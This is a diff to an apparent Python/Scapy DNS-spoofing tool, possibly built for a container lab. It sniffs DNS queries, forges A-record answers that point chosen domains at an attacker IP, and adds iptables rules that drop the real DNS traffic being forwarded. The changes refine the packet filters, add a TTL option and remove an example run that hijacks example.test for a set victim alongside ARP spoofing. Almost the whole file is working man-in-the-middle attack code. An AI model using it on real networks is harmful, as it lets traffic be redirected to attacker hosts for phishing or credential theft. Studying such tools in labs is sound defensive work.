@@ -13,7 +13,7 @@ def normalize_domain(name):
 
 
 # The container is configured with net.ipv4.ip_forward=1
-# This means that all requests which arent for it would get forwarded to the right place, 
+# This means that all requests which arent for it would get forwarded to the right place,
 # We dont want that in the case of dns spoofing, so we disable it.
 
 def dns_drop_specs(interface=None, victim_ip=None):
@@ -21,7 +21,7 @@ def dns_drop_specs(interface=None, victim_ip=None):
     for proto in ("udp", "tcp"):
         spec = []
         if interface:
-            spec += ["-i", interface]
+            spec += ["-i", str(interface)]
         if victim_ip:
             spec += ["-s", victim_ip]
         spec += ["-p", proto, "--dport", "53", "-j", "DROP"]
@@ -66,9 +66,13 @@ def teardown_dns_intercept(interface=None, victim_ip=None):
 
 def is_dns_query(packet):
     return (
-        packet.haslayer(DNS)
+        packet.haslayer(Ether)
+        and packet.haslayer(IP)
+        and packet.haslayer(UDP)
+        and packet.haslayer(DNS)
         and packet.haslayer(DNSQR)
         and packet[DNS].qr == 0
+        and packet[DNSQR].qtype == 1
     )
 
 
@@ -121,18 +125,18 @@ def install_signal_handlers():
         pass
 
 
-def spoof_dns(spoof_ip, targets=None, interface=None, victim_ip=None, count=0,manage_firewall=True):
+def spoof_dns(spoof_ip, targets=None, interface=None, victim_ip=None, count=0, manage_firewall=True, ttl=60):
     """Sniff DNS queries and answer matching ones with spoof_ip.
 
     targets:         iterable of domains to hijack, or None for all domains.
     victim_ip:       only spoof queries coming from this source IP, if set.
     count:           number of packets to sniff before stopping (0 = forever).
-    manage_firewall: disable net.ipv4.ip_forward=1.
+    manage_firewall: install/remove iptables FORWARD DROP rules for port 53.
+    ttl:             TTL in seconds for forged DNS A records.
     """
-    if interface is None:
-        interface = conf.iface
+    interface = str(conf.iface) if interface is None else str(interface)
 
-    bpf = "udp port 53"
+    bpf = "udp dst port 53"
     if victim_ip:
         bpf += f" and src host {victim_ip}"
 
@@ -143,7 +147,7 @@ def spoof_dns(spoof_ip, targets=None, interface=None, victim_ip=None, count=0,ma
             return
 
         qname = normalize_domain(packet[DNSQR].qname)
-        response = build_dns_response(packet, spoof_ip, interface=interface)
+        response = build_dns_response(packet, spoof_ip, ttl=ttl, interface=interface)
         sendp(response, iface=interface, verbose=False)
         print(f"Spoofed {qname} -> {spoof_ip} (sent to {packet[IP].src})")
 
@@ -157,13 +161,3 @@ def spoof_dns(spoof_ip, targets=None, interface=None, victim_ip=None, count=0,ma
     finally:
         if manage_firewall:
             teardown_dns_intercept(interface, victim_ip)
-
-
-if __name__ == "__main__":
-    IFACE = "eth0"
-    ATTACKER_IP = get_if_addr(IFACE)
-
-    print(f"Attacker IP on {IFACE}: {ATTACKER_IP}")
-    print("Hijacking example.test -> attacker. Requires ARP spoofing to be active.")
-
-    spoof_dns(spoof_ip=ATTACKER_IP, targets=["example.test"], interface=IFACE, victim_ip="192.168.100.10")
